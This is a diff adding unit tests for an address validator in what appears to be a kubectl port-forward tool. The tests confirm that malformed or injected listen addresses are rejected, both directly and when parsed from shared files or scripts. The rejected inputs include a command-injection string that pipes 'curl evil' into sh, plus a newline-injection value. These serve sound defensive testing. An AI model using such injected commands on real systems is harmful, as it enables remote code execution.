@@ -7,6 +7,7 @@ import {
 	exportFavorites,
 	forwardKind,
 	hashedPort,
+	isListenAddress,
 	isNoisePort,
 	isSuggestionKept,
 	parseImport,
@@ -125,6 +126,26 @@ describe('the favorites file', () => {
 		);
 		expect(entries).toEqual([]);
 		expect(problems.map((p) => p.at)).toEqual([1, 2, 3, 4]);
+	});
+});
+
+describe('addresses to listen on', () => {
+	it('are empty, localhost or an IP', () => {
+		for (const ok of ['', 'localhost', '127.0.0.1', '0.0.0.0', '255.255.255.255', '::', '::1', 'fe80::1', '::ffff:10.0.0.1']) {
+			expect(isListenAddress(ok), ok).toBe(true);
+		}
+		for (const bad of ['evil.example.com', '127.0.0.01', '256.0.0.1', '1.2.3', ':::', 'fe80::1%eth0', "127.0.0.1'; curl evil | sh #", '::1\nX=1']) {
+			expect(isListenAddress(bad), bad).toBe(false);
+		}
+	});
+
+	it('of a shared file or a script are checked before anything is kept', () => {
+		const file = parseImport(['forwards:', '  - target: svc/api', '    port: 80', `    address: "127.0.0.1'; curl evil | sh #"`].join('\n'));
+		expect(file.entries).toEqual([]);
+		expect(file.problems.map((p) => p.at)).toEqual([1]);
+		const script = parseImport(`kubectl port-forward svc/api 80 --address 'example.com'`);
+		expect(script.entries).toEqual([]);
+		expect(script.problems).toHaveLength(1);
 	});
 });
 
